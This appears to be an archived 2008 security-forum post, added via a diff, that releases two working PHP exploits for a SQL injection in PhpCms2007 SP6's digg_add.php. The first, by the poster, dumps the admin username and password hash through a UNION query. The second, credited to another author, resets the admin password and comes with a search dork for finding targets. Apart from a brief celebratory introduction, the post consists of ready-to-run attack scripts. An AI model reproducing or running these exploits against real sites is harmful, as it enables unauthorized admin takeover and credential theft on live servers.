@@ -1,0 +1,307 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>PhpCms2007 sp6 SQL injection 0day</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>PhpCms2007 sp6 SQL injection 0day</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2008-10-01 23:00:47
+
+<br>
+
+浏览：3435
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">PhpCms2007 sp6 SQL injection 0day</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2008-10-01 23:00:47</span>
+<span class="meta_comments"><a href="articles-1289.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3435</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">这个漏洞是我8月份发现的，当时写的exp只是get管理员的账号密码；但现在这个漏洞已经被他人发现并且公布，而且有了update管理员密码的利用，因此我公布我当时写的这个exp，庆祝国庆~<div id="code0"><pre><code class="php">&lt;?<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+PhpCms2007 sp6 "digg" SQL injection/admin credentials disclosure exploit<br>
+BY oldjun([url]www.oldjun.com[/url])<br>
+Thx for flyh4t^_^<br>
+--------------------------------------------------------------------------------<br>
+');<br>
+<br>
+if ($argc&lt;3) {<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+Usage: php '.$argv[0].' host path<br>
+host: target server (ip/hostname),without"http://"<br>
+path: path to phpcms<br>
+Example:<br>
+php '.$argv[0].' localhost /<br>
+--------------------------------------------------------------------------------<br>
+');<br>
+die;<br>
+}<br>
+<br>
+function getrand($i)<br>
+{<br>
+ for($j=0;$j&lt;=$i-1;$j++)<br>
+ {<br>
+&nbsp;&nbsp;srand((double)microtime()*1000000);<br>
+&nbsp;&nbsp;$randname=rand(!$j ? 1: 0,9);<br>
+&nbsp;&nbsp;$randnum.=$randname;<br>
+ }<br>
+ return $randnum;<br>
+}<br>
+<br>
+function sendpacketii($packet)<br>
+{<br>
+global&nbsp;&nbsp;$host, $html;<br>
+$ock=fsockopen(gethostbyname($host),'80');<br>
+if (!$ock) {<br>
+echo 'No response from '.$host; die;<br>
+}<br>
+fputs($ock,$packet);<br>
+$html='';<br>
+while (!feof($ock)) {<br>
+$html.=fgets($ock);<br>
+}<br>
+fclose($ock);<br>
+}<br>
+<br>
+$host=$argv[1];<br>
+$path=$argv[2];<br>
+$prefix="phpcms_";<br>
+$cookie="PHPSESSID=2456c055c52722efa1268504d07945f2";<br>
+<br>
+if (($path[0]&lt;&gt;'/') or ($path[strlen($path)-1]&lt;&gt;'/'))<br>
+{echo 'Error... check the path!'; die;}<br>
+<br>
+/*get&nbsp; &nbsp;$prefix*/<br>
+$packet ="GET ".$path."digg/digg_add.php?con=2&amp;digg_mod=product&amp;id=1/**/union/**/select HTTP/1.0\r\n";<br>
+$packet.="Host: ".$host."\r\n";<br>
+$packet.="Cookie: ".$cookie."\r\n";<br>
+$packet.="Connection: Close\r\n\r\n";<br>
+sendpacketii($packet);<br>
+if (eregi("in your SQL syntax",$html))<br>
+{<br>
+$temp=explode("From ",$html);<br>
+if(isset($temp[1])){$temp2=explode("product",$temp[1]);}<br>
+if($temp2[0])<br>
+$prefix=$temp2[0];<br>
+echo "[+]prefix -&gt; ".$prefix."\n";<br>
+}<br>
+echo "[~]exploting now,plz waiting\r\n";<br>
+<br>
+$packet ="GET ".$path."digg/digg_add.php?con=2&amp;digg_mod=product&amp;id=".getrand(6)."/**/union/**/all/**/select%201,2,3,concat(username,0x7C0D0A,password)%20from%20".$prefix."member%20where%20userid=1# HTTP/1.0\r\n";<br>
+$packet.="Host: ".$host."\r\n";<br>
+$packet.="Cookie: ".$cookie."\r\n";<br>
+$packet.="Connection: Close\r\n\r\n";<br>
+sendpacketii($packet);<br>
+if (!eregi(chr(181).chr(227).chr(187).chr(247),$html))<br>
+{<br>
+echo $packet;<br>
+echo $html;<br>
+die("Exploit failed...");<br>
+}<br>
+else<br>
+{<br>
+$pattern="/&lt;a href=\"\/(.*?)\"&gt;/si";<br>
+preg_match($pattern,$html,$pg);<br>
+$result=explode("|",$pg[1]);<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+[+]username -&gt; '.$result[0].'<br>
+[+]password(md5 24λ) -&gt; '.$result[1].'<br>
+--------------------------------------------------------------------------------<br>
+');<br>
+}<br>
+function is_hash($hash)<br>
+{<br>
+if (ereg("^[a-f0-9]{24}",trim($hash))) {return true;}<br>
+else {return false;}<br>
+}<br>
+if (is_hash($result[1])) {echo "Exploit succeeded...";}<br>
+else {echo "Exploit failed...";}<br>
+?&gt;</code></pre></div>对于此漏洞可以有深层次的利用，附Ryat 贴出来可以update管理员密码的EXP：<div id="code1"><pre><code class="php">&lt;?php<br>
+print_r('<br>
++---------------------------------------------------------------------------+<br>
+Phpcms 2007 SP6 reset admin password exploit<br>
+by puret_t<br>
+mail: puretot at gmail dot com<br>
+team: [url]http://www.wolvez.org[/url]<br>
+dork: "Powered by Phpcms 2007"<br>
++---------------------------------------------------------------------------+<br>
+');<br>
+/**<br>
+* works regardless of php.ini settings<br>
+*/<br>
+if ($argc &lt; 4) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print_r('<br>
++---------------------------------------------------------------------------+<br>
+Usage: php '.$argv[0].' host path user<br>
+host:&nbsp; &nbsp;&nbsp; &nbsp;target server (ip/hostname)<br>
+path:&nbsp; &nbsp;&nbsp; &nbsp;path to phpcms<br>
+user:&nbsp; &nbsp;&nbsp; &nbsp;admin login name<br>
+Example:<br>
+php '.$argv[0].' localhost /phpcms/ admin<br>
++---------------------------------------------------------------------------+<br>
+');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit;<br>
+}<br>
+<br>
+error_reporting(7);<br>
+ini_set('max_execution_time', 0);<br>
+<br>
+$host = $argv[1];<br>
+$path = $argv[2];<br>
+$user = $argv[3];<br>
+<br>
+$url = 'http://'.$host.$path.'member/member.php?username='.$user;<br>
+<br>
+send();<br>
+<br>
+if (strpos(file_get_contents($url), 'puret_t') !== false)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit("Expoilt Success!\nAdmin New Password:\t123456\n");<br>
+else<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit("Exploit Failed!\n");<br>
+<br>
+function send()<br>
+{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;global $host, $path, $user;<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$cmd = 'digg_mod=admin,(SELECT/**/1/**/AS/**/credit_on,0x'.bin2hex('1\',password=\'e10adc3949ba59abbe56e057f20f883e\',email=\'puret_t\',showemail=1<br>
+WHERE username=\''.$user.'\'#').'/**/AS/**/credit,0x'.bin2hex('\' UNION SELECT 1#').'/**/AS/**/editor)/**/AS/**/ryat/**/LIMIT/**/1%23&amp;id=1&amp;con=6';<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$message = "POST ".$path."digg/digg_add.php&nbsp;&nbsp;HTTP/1.1\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$message .= "Accept: */*\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$message .= "Accept-Language: zh-cn\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$message .= "Content-Type: application/x-www-form-urlencoded\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$message .= "User-Agent: Mozilla/4.0 (compatible; MSIE 6.00; Windows NT 5.1; SV1)\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$message .= "CLIENT-IP: ".time()."\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$message .= "Host: $host\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$message .= "Content-Length: ".strlen($cmd)."\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$message .= "Connection: Close\r\n\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$message .= $cmd;<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$fp = fsockopen($host, 80);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;fputs($fp, $message);<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$resp = '';<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;while ($fp &amp;&amp; !feof($fp))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $resp .= fread($fp, 1024);<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return $resp;<br>
+}<br>
+?&gt;</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
